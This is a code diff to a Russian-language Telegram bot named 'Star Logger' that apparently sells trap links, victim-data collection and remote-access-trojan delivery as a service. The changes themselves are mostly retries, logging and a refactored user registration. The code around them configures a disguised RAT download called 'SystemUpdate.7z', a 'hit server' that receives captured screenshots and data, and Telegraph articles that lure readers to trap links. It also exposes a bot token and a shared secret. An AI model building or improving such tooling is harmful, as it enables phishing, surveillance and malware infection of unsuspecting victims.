@@ -12,6 +12,7 @@ import json
 import base64
 import io
 import os
+import socket
 from datetime import datetime
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from urllib.parse import urlparse
@@ -25,7 +26,7 @@ from telegraph import Telegraph
 
 logging.basicConfig(level=logging.INFO, format="%(asctime)s [%(levelname)s] %(message)s")
 
-# ---------- CONFIG (hardcoded) ----------
+# ---------- CONFIG ----------
 BOT_TOKEN = "9185815662:AAGXQ6dj9rzieFKvuR63_uJepOe2_Nhegy4"
 BOT_USERNAME = "LoggStar_Rubot"
 ADMIN_IDS = [8297446667]
@@ -39,12 +40,11 @@ SUPPORT = "@boyfrer"
 BOT_LINK = f"https://t.me/{BOT_USERNAME}?start="
 RAT_URL = "https://github.com/geminialex12-hue/Ekskks/releases/download/V1.0/SystemUpdate.7z"
 
-# ---------- HIT SERVER (free fadehost) ----------
 HIT_SECRET = "c4f2e8a91b7d3f6e5a0c8b2d9e1f4a7c"  # ← ТОТ ЖЕ в worker.js
 HIT_PORT = 8080
-HIT_MAX_BODY = 2 * 1024 * 1024        # 2 МБ — под free-tier body cap
-SCREEN_MAX_BYTES = 800 * 1024         # 800 КБ raw — больше отбрасываем
-RATE_LIMIT_PER_MIN = 120              # 2 rps на IP
+HIT_MAX_BODY = 2 * 1024 * 1024
+SCREEN_MAX_BYTES = 800 * 1024
+RATE_LIMIT_PER_MIN = 120
 
 REF_REWARD = 0.15
 
@@ -58,6 +58,9 @@ OPENROUTER_KEY = (
 
 bot = telebot.TeleBot(BOT_TOKEN, parse_mode="HTML", num_threads=32)
 telegraph = Telegraph()
+_telegraph_obj = telegraph
+_telegraph_lock = threading.Lock()
+
 _active_ai_users = {}
 _sub_cache = {}
 _recent_hits = {}
@@ -117,22 +120,29 @@ def get_user_info(user_id):
 
 def register(user_id, username, ref_id=0):
     with _conn() as c:
-        row = c.execute("SELECT user_id FROM users WHERE user_id=?", (user_id,)).fetchone()
-        if row:
-            c.execute("UPDATE users SET username=? WHERE user_id=?", (username or "", user_id))
-            return
-        c.execute(
-            "INSERT INTO users (user_id, username, created_at, referrer_id) VALUES (?,?,?,?)",
+        cur = c.execute(
+            "INSERT OR IGNORE INTO users (user_id, username, created_at, referrer_id) "
+            "VALUES (?,?,?,?)",
             (user_id, username or "", datetime.now().isoformat(), int(ref_id)),
         )
+        is_new = cur.rowcount == 1
+        if not is_new:
+            c.execute("UPDATE users SET username=? WHERE user_id=?", (username or "", user_id))
+            return
         c.execute("INSERT OR IGNORE INTO balance (user_id, amount) VALUES (?, 0)", (user_id,))
         if ref_id and int(ref_id) != user_id:
-            ref = c.execute("SELECT user_id FROM users WHERE user_id=?", (int(ref_id),)).fetchone()
+            ref = c.execute(
+                "SELECT user_id FROM users WHERE user_id=?", (int(ref_id),)
+            ).fetchone()
             if ref:
-                c.execute("UPDATE balance SET amount = amount + ? WHERE user_id=?",
-                          (REF_REWARD, int(ref_id)))
-                c.execute("UPDATE users SET ref_balance = ref_balance + ? WHERE user_id=?",
-                          (REF_REWARD, int(ref_id)))
+                c.execute(
+                    "UPDATE balance SET amount = amount + ? WHERE user_id=?",
+                    (REF_REWARD, int(ref_id)),
+                )
+                c.execute(
+                    "UPDATE users SET ref_balance = ref_balance + ? WHERE user_id=?",
+                    (REF_REWARD, int(ref_id)),
+                )
 
 def is_premium(user_id):
     if user_id in ADMIN_IDS:
@@ -286,6 +296,29 @@ def make_trap_link(title, created_by, is_prem, username=""):
     q_user = urllib.parse.quote(username or "—")
     return f"{WORKER_URL}/t/{slug}?t={q_title}&u={q_user}&cid={created_by}", slug
 
+def _telegraph_create_page(title, html_content, retries=3):
+    global _telegraph_obj
+    last_err = None
+    for attempt in range(retries):
+        with _telegraph_lock:
+            try:
+                page = _telegraph_obj.create_page(
+                    title=title,
+                    html_content=html_content,
+                    author_name="Star Logger",
+                    author_url=f"https://t.me/{BOT_USERNAME}",
+                )
+                return page
+            except Exception as e:
+                last_err = e
+                logging.warning("telegraph attempt %d failed: %s", attempt + 1, e)
+                try:
+                    _telegraph_obj = Telegraph()
+                except Exception:
+                    pass
+        time.sleep(1.2 * (attempt + 1))
+    raise last_err
+
 def make_article(title, text, img_url, author_id):
     u = get_user_info(author_id)
     username = (u["username"] if u else "") or ""
@@ -295,16 +328,20 @@ def make_article(title, text, img_url, author_id):
     html_content = f"<p>{safe_text}</p><p><a href='{safe_url}'>Продолжение тут</a></p>"
     if img_url and img_url.startswith("http"):
         html_content += f"<img src='{html.escape(img_url, quote=True)}'>"
+
     try:
-        page = telegraph.create_page(title=(title or "—")[:120], html_content=html_content)
+        page = _telegraph_create_page((title or "—")[:120], html_content)
         url = f"https://telegra.ph/{page['path']}"
         return (
             f"<b>⭐️ Статья создана</b>\n\nТема: {html.escape(title or '—')}\n"
             f"Ссылка: {url}\nЛовушка: <code>{trap_url}</code>"
         ), url
     except Exception as e:
+        logging.warning("telegraph failed for slug=%s: %s", slug, e)
         return (
-            f"⚠️ Ошибка Telegraph: {e}\n\nНо ловушка создана:\n<code>{trap_url}</code>"
+            f"<b>⭐️ Ловушка создана</b>\n\nТема: {html.escape(title or '—')}\n"
+            f"<i>Telegraph недоступен ({type(e).__name__}), ссылка-ловушка рабочая.</i>\n"
+            f"Ловушка: <code>{trap_url}</code>"
         ), trap_url
 
 # ---------- RAT ----------
@@ -668,7 +705,10 @@ def cmd_start(message):
             ref_id = int(parts[1].split("_", 1)[1])
         except Exception:
             ref_id = 0
-    register(uid, message.from_user.username or "", ref_id)
+    try:
+        register(uid, message.from_user.username or "", ref_id)
+    except Exception as e:
+        logging.warning("register failed uid=%s: %s", uid, e)
     if not check_sub(uid) and uid not in ADMIN_IDS:
         kb = types.InlineKeyboardMarkup().add(
             types.InlineKeyboardButton("📢 Подписаться", url=CHANNEL_LINK),
@@ -1125,7 +1165,12 @@ def _pending_step(message):
 
 # ---------- ENTRY ----------
 if __name__ == "__main__":
+    logging.info(f"pid={os.getpid()} host={socket.gethostname()}")
     db_init()
+    try:
+        bot.delete_webhook(drop_pending_updates=False)
+    except Exception as e:
+        logging.warning("delete_webhook: %s", e)
     threading.Thread(target=reminder_worker, daemon=True).start()
     threading.Thread(target=_start_hit_server, daemon=True).start()
     logging.info(f"hit server on 0.0.0.0:{HIT_PORT}/webhook_hit")
